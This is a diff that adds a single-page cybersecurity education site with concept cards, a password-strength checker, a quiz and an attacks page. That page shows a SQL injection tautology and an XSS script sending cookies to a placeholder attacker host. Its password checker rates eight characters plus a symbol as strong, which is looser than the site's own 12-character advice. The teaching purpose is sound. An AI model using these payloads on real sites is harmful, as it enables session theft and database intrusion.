@@ -1,0 +1,365 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CyberGuard Pro | Education</title>
+    <style>
+        :root {
+            --bg: #0b0f19;
+            --nav-bg: #161b22;
+            --accent: #58a6ff;
+            --card: #21262d;
+            --text: #c9d1d9;
+            --success: #238636;
+            --danger: #da3633;
+        }
+
+        body {
+            font-family: 'Segoe UI', sans-serif;
+            background-color: var(--bg);
+            color: var(--text);
+            margin: 0;
+            line-height: 1.6;
+        }
+
+        /* NAVIGATION BAR */
+        nav {
+            background-color: var(--nav-bg);
+            display: flex;
+            justify-content: center;
+            padding: 1rem;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+            border-bottom: 1px solid #30363d;
+        }
+
+        nav button {
+            background: none;
+            border: none;
+            color: var(--text);
+            padding: 10px 20px;
+            cursor: pointer;
+            font-size: 1rem;
+            font-weight: 600;
+            transition: 0.3s;
+        }
+
+        nav button:hover, nav button.active {
+            color: var(--accent);
+            border-bottom: 2px solid var(--accent);
+        }
+
+        /* LAYOUT */
+        .page {
+            display: none; /* Hidden by default */
+            max-width: 800px;
+            margin: 40px auto;
+            padding: 20px;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .active-page { display: block; }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .card {
+            background: var(--card);
+            border-radius: 12px;
+            padding: 30px;
+            border: 1px solid #30363d;
+            margin-bottom: 20px;
+        }
+
+        h1, h2 { color: var(--accent); }
+
+        /* INTERACTIVE ELEMENTS */
+        input, .quiz-option {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border-radius: 6px;
+            border: 1px solid #30363d;
+            background: #0d1117;
+            color: white;
+            box-sizing: border-box;
+        }
+
+        .quiz-option {
+            text-align: left;
+            cursor: pointer;
+            display: block;
+            transition: 0.2s;
+        }
+
+        .quiz-option:hover { background: #30363d; }
+
+        .btn-action {
+            background: var(--accent);
+            color: #0b0f19;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 6px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        .result {
+            margin-top: 15px;
+            padding: 10px;
+            font-weight: bold;
+        }
+
+        code { color: #ff7b72; background: #161b22; padding: 2px 4px; border-radius: 4px; }
+    </style>
+</head>
+<body>
+
+    <nav>
+        <button onclick="showPage('home')" id="btn-home" class="active">Home</button>
+        <button onclick="showPage('concepts')" id="btn-concepts">Concepts</button>
+        <button onclick="showPage('passwords')" id="btn-passwords">Passwords</button>
+        <button onclick="showPage('attacks')" id="btn-attacks">Common Attacks</button>
+        <button onclick="showPage('quiz')" id="btn-quiz">Final Exam</button>
+    </nav>
+
+    <div id="home" class="page active-page">
+        <h1>Welcome to CyberGuard Pro</h1>
+        <div class="card">
+            <p>Cybersecurity is the practice of protecting systems, networks, and programs from digital attacks. These cyberattacks are usually aimed at accessing, changing, or destroying sensitive information.</p>
+        </div>
+    </div>
+
+    <div id="concepts" class="page">
+        <h1>Cybersecurity Concepts</h1>
+        <div class="card">
+            <h2>Basic Concepts</h2>
+            <ul>
+                <li>
+                    <strong>Confidentiality, Integrity, Availability (CIA Triad):</strong> The core principles of information security.
+                    <br><em>Example:</em> Confidentiality ensures your private messages aren't read by others; integrity ensures they aren't altered; availability means you can access them when you need to.
+                </li>
+                <li>
+                    <strong>Phishing:</strong> Tricking individuals into revealing sensitive information through deceptive emails or messages.
+                    <br><em>Example:</em> An email pretending to be from your bank asks you to click a link to "verify your account" and enter your login details on a fake website.
+                </li>
+                <li>
+                    <strong>Malware:</strong> Malicious software designed to harm or exploit any programmable device, service or network.
+                    <br><em>Example:</em> A ransomware program encrypts all your documents and demands payment to unlock them.
+                </li>
+                <li>
+                    <strong>Social Engineering:</strong> The art of manipulating people so they give up confidential information.
+                    <br><em>Example:</em> An attacker calls an employee, pretending to be IT support, and convinces them to reveal their password.
+                </li>
+            </ul>
+        </div>
+        <div class="card">
+            <h2>Medium Concepts</h2>
+            <ul>
+                <li>
+                    <strong>Network Security (Firewalls, IDS/IPS):</strong> Protecting network traffic and infrastructure from unauthorized access and threats.
+                    <br><em>Example:</em> A firewall blocks incoming traffic from suspicious IP addresses, preventing unauthorized access to your home network.
+                </li>
+                <li>
+                    <strong>Cryptography:</strong> The practice of secure communication techniques that allow only the sender and intended recipient of a message to view its contents.
+                    <br><em>Example:</em> Encrypting your WhatsApp messages ensures that only you and the recipient can read them, even if intercepted.
+                </li>
+                <li>
+                    <strong>Vulnerability Assessment:</strong> The process of identifying, quantifying, and prioritizing the vulnerabilities in a system.
+                    <br><em>Example:</em> Running a scan on a web application to find outdated software versions or misconfigurations that an attacker could exploit.
+                </li>
+            </ul>
+        </div>
+        <div class="card">
+            <h2>Advanced Concepts</h2>
+            <ul>
+                <li>
+                    <strong>Zero-Day Exploits:</strong> Attacks that take advantage of a previously unknown vulnerability.
+                    <br><em>Example:</em> A new bug is discovered in an operating system, and attackers exploit it to gain control of computers *before* the vendor can release a patch.
+                </li>
+                <li>
+                    <strong>Threat Intelligence:</strong> Information an organization uses to understand the threats that have, will, or are currently targeting the organization.
+                    <br><em>Example:</em> A company subscribes to a threat intelligence feed that warns them about new phishing campaigns targeting their industry, allowing them to prepare defenses.
+                </li>
+                <li>
+                    <strong>Incident Response and Forensics:</strong> The process of responding to and investigating a security breach.
+                    <br><em>Example:</em> After a server is hacked, an incident response team isolates the server, analyzes logs to understand how the breach occurred, and restores service.
+                </li>
+            </ul>
+        </div>
+    </div>
+
+    <div id="passwords" class="page">
+        <h1>Password Security</h1>
+        <div class="card">
+            <h2>The Brute Force Lab</h2>
+            <p>Complexity is your best defense. Use at least 12 characters, including numbers and symbols.</p>
+            <input type="password" id="passInput" placeholder="Test a password..." oninput="testPass()">
+            <div id="passResult" class="result"></div>
+        </div>
+    </div>
+
+    <div id="attacks" class="page">
+        <h1>Understanding Attacks</h1>
+        <div class="card">
+            <h2>SQL Injection (SQLi)</h2>
+            <p>Attackers insert malicious SQL code into input fields. If the database executes it, they can bypass security.</p>
+            <code>SELECT * FROM users WHERE user='admin' AND pass='' OR 1=1 --'</code>
+            <p>The <code>--</code> tells the database to ignore the rest of the query!</p>
+        </div>
+        <div class="card">
+            <h2>Cross-Site Scripting (XSS)</h2>
+            <p>An attacker injects malicious scripts into content from otherwise trusted websites. When you visit the site, the script runs in your browser.</p>
+            <code>&lt;script&gt;document.location='http://attacker.com/steal_cookie.cgi?c='+document.cookie&lt;/script&gt;</code>
+            <p>This code could steal the user's session cookie, allowing the attacker to impersonate them.</p>
+        </div>
+        <div class="card">
+            <h2>Man-in-the-Middle (MitM)</h2>
+            <p>An attacker secretly relays and possibly alters the communications between two parties who believe they are directly communicating with each other.</p>
+            <p><em>Example:</em> Connecting to a fake public Wi-Fi network that looks legitimate. The network's owner can then intercept your web traffic.</p>
+        </div>
+        <div class="card">
+            <h2>Denial-of-Service (DDoS)</h2>
+            <p>A DDoS attack floods a server with overwhelming traffic, making the service unavailable to legitimate users.</p>
+            <p><em>Example:</em> Thousands of compromised computers (a botnet) all try to access a single website at the same time, causing it to crash.</p>
+        </div>
+        <div class="card">
+            <h2>Malware Types</h2>
+            <ul>
+                <li><strong>Ransomware:</strong> Encrypts your files and demands payment.</li>
+                <li><strong>Spyware:</strong> Secretly records your activity (like keyloggers).</li>
+                <li><strong>Trojan:</strong> Disguises itself as legitimate software.</li>
+            </ul>
+        </div>
+    </div>
+
+    <div id="quiz" class="page">
+        <h1>Final Assessment</h1>
+        <div class="card" id="quiz-container">
+            <h3 id="question-text">Loading question...</h3>
+            <div id="options-container"></div>
+            <div id="quiz-feedback" class="result"></div>
+        </div>
+    </div>
+
+    <script>
+        // PAGE NAVIGATION LOGIC
+        function showPage(pageId) {
+            document.querySelectorAll('.page').forEach(p => p.classList.remove('active-page'));
+            document.querySelectorAll('nav button').forEach(b => b.classList.remove('active'));
+            
+            document.getElementById(pageId).classList.add('active-page');
+            document.getElementById('btn-' + pageId).classList.add('active');
+            
+            if(pageId === 'quiz') startQuiz();
+        }
+
+        // PASSWORD LAB LOGIC
+        function testPass() {
+            const val = document.getElementById('passInput').value;
+            const res = document.getElementById('passResult');
+            if (val.length < 8) {
+                res.innerHTML = "❌ Too Short"; res.style.color = "var(--danger)";
+            } else if (!/[!@#$%^&*]/.test(val)) {
+                res.innerHTML = "⚠️ Add Symbols"; res.style.color = "orange";
+            } else {
+                res.innerHTML = "✅ Strong Password"; res.style.color = "var(--success)";
+            }
+        }
+
+        // QUIZ SYSTEM DATA
+        const quizData = [
+            {
+                q: "What does the 'A' in the CIA Triad stand for?",
+                o: ["Authentication", "Availability", "Authorization", "Accounting"],
+                a: 1
+            },
+            {
+                q: "Which attack uses a 'Tautology' like 1=1?",
+                o: ["Phishing", "DDoS", "SQL Injection", "Man-in-the-middle"],
+                a: 2
+            },
+            {
+                q: "What type of malware demands money to unlock your files?",
+                o: ["Spyware", "Ransomware", "Adware", "Worm"],
+                a: 1
+            },
+            {
+                q: "What is the primary goal of a Cross-Site Scripting (XSS) attack?",
+                o: ["To steal server data", "To inject malicious scripts into a website", "To shut down a server", "To guess a user's password"],
+                a: 1
+            },
+            {
+                q: "An attacker sets up a fake Wi-Fi network to intercept traffic. What is this called?",
+                o: ["DDoS", "SQL Injection", "Man-in-the-Middle", "Phishing"],
+                a: 2
+            },
+            {
+                q: "What is the main purpose of a DDoS attack?",
+                o: ["To steal data", "To make a service unavailable", "To gain admin access", "To install malware"],
+                a: 1
+            },
+            {
+                q: "What is the practice of secure communication that prevents third parties from reading private messages?",
+                o: ["Cryptography", "Social Engineering", "Forensics", "Vulnerability Assessment"],
+                a: 0
+            }
+        ];
+
+        let currentQuestion = 0;
+        let score = 0;
+
+        function startQuiz() {
+            currentQuestion = 0;
+            score = 0;
+            loadQuestion();
+        }
+
+        function loadQuestion() {
+            const q = quizData[currentQuestion];
+            document.getElementById('question-text').innerText = q.q;
+            const optionsDiv = document.getElementById('options-container');
+            optionsDiv.innerHTML = '';
+            document.getElementById('quiz-feedback').innerText = '';
+
+            q.o.forEach((opt, index) => {
+                const btn = document.createElement('button');
+                btn.className = 'quiz-option';
+                btn.innerText = opt;
+                btn.onclick = () => checkAnswer(index);
+                optionsDiv.appendChild(btn);
+            });
+        }
+
+        function checkAnswer(index) {
+            const feedback = document.getElementById('quiz-feedback');
+            if(index === quizData[currentQuestion].a) {
+                score++;
+                feedback.innerHTML = "✅ Correct!";
+                feedback.style.color = "var(--success)";
+            } else {
+                feedback.innerHTML = "❌ Incorrect.";
+                feedback.style.color = "var(--danger)";
+            }
+
+            setTimeout(() => {
+                currentQuestion++;
+                if(currentQuestion < quizData.length) {
+                    loadQuestion();
+                } else {
+                    document.getElementById('quiz-container').innerHTML = `
+                        <h2>Quiz Complete!</h2>
+                        <p>Your Score: ${score} / ${quizData.length}</p>
+                        <button class="btn-action" onclick="showPage('home')">Back to Home</button>
+                    `;
+                }
+            }, 1500);
+        }
+    </script>
+<div id="santiago-footer" style="position: fixed; bottom: 0; left: 0; right: 0; background: rgba(0,0,0,0.4); color: #fff; text-align: center; padding: 4px; font-size: 10px; z-index: 9999;">Built by Santiago Paniagua in MED-COL</div>
+</body>
+</html>
